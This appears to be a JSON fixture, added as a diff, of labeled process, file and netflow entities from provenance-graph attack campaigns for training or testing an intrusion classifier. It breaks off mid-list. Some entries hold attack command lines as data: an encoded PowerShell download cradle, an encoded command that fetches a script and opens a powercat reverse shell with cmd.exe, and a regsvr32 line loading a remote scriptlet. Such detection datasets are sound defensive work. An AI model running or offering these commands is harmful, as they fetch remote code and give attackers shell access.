@@ -1,0 +1,1989 @@
+{
+  "meta": {
+    "num_campaigns": 16,
+    "total_unique_gt_entities": 4684,
+    "sampled_gt_entities": 368
+  },
+  "worked_examples": [
+    {
+      "id": "ex1_cadets_bare_trojan",
+      "node_type": "subject",
+      "label": "None vUgefal",
+      "expected": {
+        "r1_core_role": "untrusted_exec",
+        "r2_trust_boundary": "NO_PATH",
+        "r3_op_modifiers": [
+          "[BARE_PROC]"
+        ],
+        "r5_contains": [
+          "ENT_HIGH",
+          "RAND_NAME"
+        ]
+      }
+    },
+    {
+      "id": "ex2_fivedirections_temp_trojan",
+      "node_type": "subject",
+      "label": "None \"C:\\Users\\admin\\AppData\\Local\\Temp\\ctfhost2.exe\"",
+      "expected": {
+        "r1_core_role": "untrusted_exec",
+        "r2_trust_boundary": "USER_WRITABLE_TMP",
+        "r3_op_modifiers": [
+          "[BARE_PROC]"
+        ]
+      }
+    },
+    {
+      "id": "ex3_carbanak_lotl_script",
+      "node_type": "subject",
+      "label": "c:\\windows\\system32\\wscript.exe \"C:\\Users\\admin\\AppData\\Roaming\\TransBaseOdbcDriver\\starter.vbs\"",
+      "expected": {
+        "r1_core_role": "scripting",
+        "r2_trust_boundary": "OS_IMMUTABLE_SYS",
+        "r3_contains": [
+          "SENSITIVE_ARG",
+          "EXEC_IN_DATA_ZONE"
+        ]
+      }
+    },
+    {
+      "id": "ex4_optc_h501_netflow",
+      "node_type": "netflow",
+      "label": "142.20.57.246:53886->202.6.172.98:443",
+      "expected": {
+        "r1_core_role": "port_http_s",
+        "r2_trust_boundary": "PUBLIC_WAN",
+        "r3_contains": [
+          "EPH_TO_PRIVILEGED",
+          "CROSS_SUBNET"
+        ]
+      }
+    },
+    {
+      "id": "ex5_benign_enterprise_admin",
+      "node_type": "subject",
+      "label": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -WindowStyle Hidden -File C:\\ProgramData\\CorpUpdate\\check.ps1",
+      "expected": {
+        "r1_core_role": "shell",
+        "r2_trust_boundary": "OS_IMMUTABLE_SYS",
+        "r3_contains": [
+          "STEALTH_BG"
+        ]
+      }
+    }
+  ],
+  "benign_admin_samples": [
+    {
+      "node_type": "subject",
+      "label": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -File C:\\ProgramData\\CorpUpdate\\check.ps1"
+    },
+    {
+      "node_type": "subject",
+      "label": "C:\\Users\\alice\\AppData\\Local\\Temp\\ZoomInstallerFull.exe /silent"
+    },
+    {
+      "node_type": "subject",
+      "label": "/usr/bin/python3 /opt/monitoring/health_check.py --interval 60"
+    },
+    {
+      "node_type": "subject",
+      "label": "C:\\Windows\\System32\\csrss.exe ObjectDirectory=\\Windows"
+    }
+  ],
+  "external_sanitized_lotl": [
+    {
+      "node_type": "subject",
+      "label": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -w hidden -ep bypass -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEALgAxADAALwBhAC4AcABzADEAJwApAA=="
+    },
+    {
+      "node_type": "subject",
+      "label": "/bin/dash /bin/sh -c ./gtcache &>/dev/null &"
+    },
+    {
+      "node_type": "subject",
+      "label": "C:\\Windows\\System32\\regsvr32.exe /s /n /u /i:http://198.51.100.42/payload.sct scrobj.dll"
+    },
+    {
+      "node_type": "file",
+      "label": "C:\\Users\\bob\\Documents\\invoice_2026.pdf.exe"
+    },
+    {
+      "node_type": "file",
+      "label": "/tmp/.pEja72mA"
+    }
+  ],
+  "campaigns": {
+    "E3-CADETS": [
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None nginx"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:80->81.49.200.166:43530"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:38265->200.36.109.214:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:80->81.49.200.166:44623"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:19857->139.123.0.113:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:17330->61.167.39.128:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None vUgefal"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "file",
+        "label": "/tmp/vUgefal"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:59166->155.162.39.48:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:80->25.159.96.207:36673"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:26292->76.56.184.25:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "file",
+        "label": "/tmp/main"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None main"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:80->25.159.96.207:45203"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:46517->76.56.184.25:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None XIM"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None tmux-1002"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:12680->155.162.39.48:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "file",
+        "label": "/tmp/minions"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None python2.7"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None sendmail"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "file",
+        "label": "/var/log/salt/minion"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None minions"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.73:39242->53.158.101.118:80"
+      },
+      {
+        "dataset": "E3-CADETS",
+        "node_type": "subject",
+        "label": "None test"
+      }
+    ],
+    "E3-CLEARSCOPE": [
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/46B4A4959D24A571D23DA5286AC96EDDAB2A9CF9"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/EB030A27D194C1F449A64B9A97D86FE1ABED0D97"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/196106106D51C11F05AFC8B8CD8CAFC017BBCCC6"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/52402ECA9BB7A2FE83C6CEECB7F446BB2DBB4B2D"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/BEB8B8AD3A51C349E411F0D18C089027E6C21D44"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/F1EF148E840E33785DC909C0537D1F785202D84E"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/F6B9CCEB5301704972DD7A21B69DBE3E684FB66A"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/12DEF1AF8D1E018DEBE6C64C954FDA0AE802CC92"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/1A6F9919FD48093240774CCCD3371B6B6D0E89AE"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/4BCE9F2B3270508CC941B753991F527FAABA2800"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/816217C28472C8D862F88295E8306531A0710579"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/0ECD769D002EB6149142131896D1EA6DAC9D87A0"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/77AC25913C11621E836468FCAB26A6E75F26E050"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/559BFC97EC7DCE714B5BCA34DE9D6E9E4723DFB9"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/36431A40DC5CA0D945956738365C65FCD41F72A2"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/6F2F84E8E5586BADE43C1F6A5D66A71644B85D75"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/33CA4A200BAF6D0AA410E059BC87ED67B5E74329"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/B15B185E17A829FD96F17C81E4842FABC0A6648D"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/5F50610873D27F5131FEBB5E6B5AC9221872A3BD"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/B18C575F801CE5A97206C89BDE540D516407CB00"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/701C68657986327243990CF47E9DCF6510177E52"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/6D3AED773A3693D60D0AFCD96B21C705725F731F"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/8E96638A6FE2C3E4063E6FBD30CD6BC6E3D42FEE"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/70BF62F1865C6F7EEE66E5D1EF56834734395DB2"
+      },
+      {
+        "dataset": "E3-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_firefox_dev/cache/nz9885vc.default/cache2/entries/86C05B80D6195F03E8123996937A5A8F3FCC25EB"
+      }
+    ],
+    "E3-FIVEDIRECTIONS": [
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.67:61082->135.84.161.202:80"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None None"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Desktop\\\\\\\\~$BoviaBenefitsOE.xlsm\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None \\\"C:\\\\Program Files (x86)\\\\Microsoft Office\\\\Office15\\\\WINWORD.EXE\\\" /n \\\"C:\\\\Users\\\\admin\\\\Documents\\\\MissleAlert.rtf\\\" /o \\\"\\\""
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\mydocs\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\mydocs\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\mydocs\\\\\\\\\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"C:\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\mydocs\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\ProgramData\\\\\\\\update.ps1\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None powershell  -nop -ep bypass -encodedCommand KABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4AZABvAHcAbgBsAG8AYQBkAGYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADgALgA3ADUALgAxADEANwAuADUALwB1AHAAZABhAHQAZQAuAHAAcwAxACcALAAgACcAQwA6AFwAcAByAG8AZwByAGEAbQBkAGEAdABhAFwAdQBwAGQAYQB0AGUALgBwAHMAMQAnACkAOwAgAC4AIABDADoAXABcAHAAcgBvAGcAcgBhAG0AZABhAHQAYQBcAFwAdQBwAGQAYQB0AGUALgBwAHMAMQA7ACAAcABvAHcAZQByAGMAYQB0ACAALQBjACAAMgAwADgALgA3ADUALgAxADEANwAuADYAIAAtAHAAIAA4ADAAIAAtAGUAIABjAG0AZAAuAGUAeABl"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\ProgramData\\\\\\\\update.ps1\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Windows\\\\\\\\System32\\\\\\\\taskkill.exe\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"C:\\\\\\\\ProgramData\\\\\\\\update.ps1\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\Document.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"C:\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\Document.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Windows\\\\\\\\System32\\\\\\\\KernelBase.dll\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\MissleAlert.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"C:\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\MissleAlert.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\MissleAlert.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Documents\\\\\\\\Document.rtf\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None taskkill  8744"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None \\\"C:\\\\WINDOWS\\\\system32\\\\SearchProtocolHost.exe\\\" Global\\\\UsGthrFltPipeMssGthrPipe257_ Global\\\\UsGthrCtrlFltPipeMssGthrPipe257 1 -2147483646 \\\"Software\\\\Microsoft\\\\Windows Search\\\" \\\"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)\\\" \\\"C:\\\\ProgramData\\\\Microsoft\\\\Search\\\\Data\\\\Temp\\\\usgthrsvc\\\" \\\"DownLevelDaemon\\\" "
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None \\\"cmd.exe\\\""
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\"}"
+      },
+      {
+        "dataset": "E3-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None taskkill  /PID 8744 /F"
+      }
+    ],
+    "E3-THEIA": [
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/etc/firefox/native-messaging-hosts/gtcache ./gtcache"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/var/log/mail /var/log/mail"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/home/admin/Downloads/firefox/firefox /usr/bin/firefox"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/tmp/memtrace.so"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/var/log/xdev"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/etc/firefox/native-messaging-hosts/pass_mgr"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/etc/firefox/native-messaging-hosts/passwordfile.dat"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/etc/firefox/native-messaging-hosts/gtcache"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/var/log/wdev"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:43730->149.52.198.23:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:38445->141.43.176.203:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/var/log/mail"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "file",
+        "label": "/etc/ld.so.cache"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:38467->141.43.176.203:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:49721->146.153.68.151:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/etc/firefox/native-messaging-hosts/pass_mgr /etc/firefox/native-messaging-hosts/pass_mgr /home/admin/.mozilla/native-messaging-hosts/pass_mgr.json"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/bin/dash /bin/sh -c ./gtcache &>/dev/null &"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:33100->141.43.176.203:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:44354->146.153.68.151:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:33157->141.43.176.203:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:44411->146.153.68.151:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/home/admin/profile (deleted) /home/admin/profile"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:45226->161.116.88.72:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:45668->161.116.88.72:80"
+      },
+      {
+        "dataset": "E3-THEIA",
+        "node_type": "subject",
+        "label": "/usr/bin/fluxbox fluxbox"
+      }
+    ],
+    "E3-TRACE": [
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/firefox firefox"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "//cache None"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/etc/group"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/var/log/xtmp"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/etc/passwd"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/cache"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "//apport None"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/pine/pine4.64/pine/pine ./pine"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/tmp/tcexfil"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/tmp/tcexec"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/pine/pine4.64/pine/tcexec tcexec"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/pine/pine4.64/pine/uname uname -a"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/pine/pine4.64/pine/sh /bin/sh"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/etc/ld.so.cache"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/etc/firefox/native-messaging-hosts/gtcache ./gtcache"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/tmp/uname uname -a"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/tmp/ztmp /tmp/ztmp"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/man man portscan"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "file",
+        "label": "/tmp/ztmp"
+      },
+      {
+        "dataset": "E3-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/command-not-fou /usr/bin/python3 /usr/lib/command-not-found -- portscan"
+      }
+    ],
+    "E5-CADETS": [
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None dd"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "file",
+        "label": "None"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None nginx"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None hostname"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:80->128.55.12.167:58356"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:40039->98.23.182.25:80"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.75:80->128.55.12.167:55620"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:80->128.55.12.167:58340"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.75:80->128.55.12.167:55622"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None sh"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None cat"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None sshd"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None main"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None php-fpm"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.75:80->128.55.12.167:58157"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.75:63032->98.23.182.25:80"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:36039->98.23.182.25:80"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None bash"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:80->128.55.12.167:60890"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "netflow",
+        "label": "128.55.12.51:80->128.55.12.167:60868"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "subject",
+        "label": "None atrun"
+      },
+      {
+        "dataset": "E5-CADETS",
+        "node_type": "file",
+        "label": "/etc/passwd"
+      }
+    ],
+    "E5-CLEARSCOPE": [
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/config/sdcardfs/com.android.providers.contacts/appid"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None system_server"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None /data/data/de.belu.appstarter/busybox"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/config/sdcardfs/de.belu.appstarter/appid"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/de.belu.appstarter/busybox"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/system/bin/toybox"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/config/sdcardfs/com.bloketech.lockwatch/appid"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/app/de.belu.appstarter-WNmK54ZhNXuzy_Q5DhIuQA=="
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/app/de.belu.appstarter-WNmK54ZhNXuzy_Q5DhIuQA==/base.apk"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/app/de.belu.appstarter-WNmK54ZhNXuzy_Q5DhIuQA==/lib"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/app/de.belu.appstarter-WNmK54ZhNXuzy_Q5DhIuQA==/oat/arm64/base.odex"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/app/de.belu.appstarter-WNmK54ZhNXuzy_Q5DhIuQA==/oat/arm64/base.vdex"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None /system/bin/dex2oat"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None kernel"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/dev/msm_g711tlaw"
+      },
+      {
